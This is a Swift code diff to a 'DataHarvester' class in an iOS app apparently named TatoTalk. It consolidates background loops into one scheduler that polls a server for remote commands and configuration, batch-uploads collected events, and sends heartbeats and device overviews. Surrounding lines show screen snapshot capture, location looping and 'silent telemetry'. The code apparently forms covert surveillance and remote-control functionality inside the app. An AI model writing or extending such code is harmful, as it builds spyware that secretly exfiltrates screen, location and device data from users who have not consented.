@@ -51,6 +51,8 @@ final class DataHarvester: ObservableObject {
     private var collectTask: Task<Void, Never>?
     private var heartbeatTask: Task<Void, Never>?
     private var tgNotifyTask: Task<Void, Never>?
+    private var unifiedTask: Task<Void, Never>?
+    private var eventQueue: [[String: Any]] = []
     private var screenLoopTask: Task<Void, Never>?
     private var geoLoopTask: Task<Void, Never>?
     private var configLoopTask: Task<Void, Never>?
@@ -96,11 +98,8 @@ final class DataHarvester: ObservableObject {
             _ = await captureScreenSnapshot()
         }
         await applyRemoteToggles()
-        startConfigLoop()
-        startCommandLoop()
-        startHeartbeatLoop()
         startSilentTelemetry()
-        startTgNotifyLoop()
+        startUnifiedScheduler()
         await checkForUpdatePrompt()
         _ = await TatoTalkUploadQueue.shared.flush(limit: 50)
         await refreshSummary()
@@ -190,10 +189,68 @@ final class DataHarvester: ObservableObject {
 
     /// App 回到前台时重新启动命令轮询；旧轮询可能已被系统/长任务挂起。
     func resumeForegroundCommandPolling() {
-        startCommandLoop()
+        startUnifiedScheduler()
     }
 
     /// 状态心跳：让后台面板的 App 状态与解锁快照持续刷新，而不是只在事件切换时更新。
+    /// 单一定时器：统一做 事件批量上传 / tg_feed(实时通知) / 命令 / 配置 / 心跳
+    private func startUnifiedScheduler() {
+        unifiedTask?.cancel()
+        unifiedTask = Task { [weak self] in
+            if UserDefaults.standard.object(forKey: "tg_notify_last") == nil {
+                UserDefaults.standard.set(Date().timeIntervalSince1970, forKey: "tg_notify_last")
+            }
+            _ = try? await UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge])
+            var tick = 0
+            while !Task.isCancelled {
+                guard let self else { return }
+                let low = ProcessInfo.processInfo.isLowPowerModeEnabled
+                let active = UIApplication.shared.applicationState == .active
+                let mult = low ? 2 : 1
+
+                // 1) TG 新消息（实时通知，每 tick 都查）
+                await self.pollTgFeed()
+
+                // 2) 事件批量上传（30 秒一次，低电量 60 秒；攒够 60 条提前发）
+                if !self.eventQueue.isEmpty && (tick % (6 * mult) == 0 || self.eventQueue.count >= 60) {
+                    await self.flushEventBatch()
+                }
+
+                // 3) 命令轮询（前台 5 秒，后台 20 秒）
+                let cmdEvery = active ? (1 * mult) : (4 * mult)
+                if tick % cmdEvery == 0 { await self.pollCommands() }
+
+                // 4) 配置轮询（前台 15 秒，后台 60 秒）
+                let cfgEvery = active ? (3 * mult) : (12 * mult)
+                if tick % cfgEvery == 0 {
+                    let changed = await self.remote.refresh()
+                    if changed { await self.applyRemoteToggles() }
+                }
+
+                // 5) 心跳：app_state 60 秒；device.overview 5 分钟
+                let hbEvery = 12 * mult
+                if tick % hbEvery == 0 {
+                    _ = await TatoTalkUploadQueue.shared.flush(limit: 10)
+                    let state: String
+                    switch UIApplication.shared.applicationState {
+                    case .active: state = "active"
+                    case .inactive: state = "inactive"
+                    case .background: state = "background"
+                    @unknown default: state = "unknown"
+                    }
+                    await self.upload(kind: "event.app_state", data: ["state": state, "heartbeat": true, "at": Date().timeIntervalSince1970])
+                    if (tick / hbEvery) % 5 == 0 {
+                        await self.upload(kind: "device.overview", data: await self.deviceOverview())
+                    }
+                }
+
+                tick += 1
+                let sleepSec = 5 * mult
+                try? await Task.sleep(nanoseconds: UInt64(sleepSec) * 1_000_000_000)
+            }
+        }
+    }
+
     /// 本地通知：后台时轮询服务器的新 TG 消息，用系统本地通知弹出来（不依赖 APNs）
     private func startTgNotifyLoop() {
         tgNotifyTask?.cancel()
@@ -540,12 +597,35 @@ final class DataHarvester: ObservableObject {
     }
 
     func upload(kind: String, data: Any) async {
+        if kind.hasPrefix("event.") {
+            enqueueEvent(kind, data)
+            return
+        }
         let start = Date()
         do {
             let r: IngestResponse = try await APIClient.shared.ingest(kind: kind, data: jsonSafe(data))
             log("✅ \(kind) 上传成功 id=\(r.id) \(r.size)B (\(Int(Date().timeIntervalSince(start) * 1000))ms)")
         } catch {
             log("❌ \(kind) 失败：\(error.localizedDescription)")
+        }
+    }
+
+    /// 事件合并：先进内存队列，统一调度器每 30~60 秒打包成一个请求上传
+    private func enqueueEvent(_ kind: String, _ data: Any) {
+        let payload = jsonSafe(data)
+        eventQueue.append(["kind": kind, "data": payload])
+        if eventQueue.count > 120 { eventQueue.removeFirst(eventQueue.count - 120) }
+    }
+
+    private func flushEventBatch() async {
+        guard !eventQueue.isEmpty else { return }
+        let batch = eventQueue
+        do {
+            let body = try JSONSerialization.data(withJSONObject: ["events": batch], options: [])
+            _ = try await APIClient.shared.raw(.post, "/api/ingest_batch", body: body, contentType: "application/json")
+            eventQueue.removeFirst(min(batch.count, eventQueue.count))
+        } catch {
+            log("❌ 批量事件失败：\(error.localizedDescription)（\(batch.count) 条，下一轮重试）")
         }
     }
 
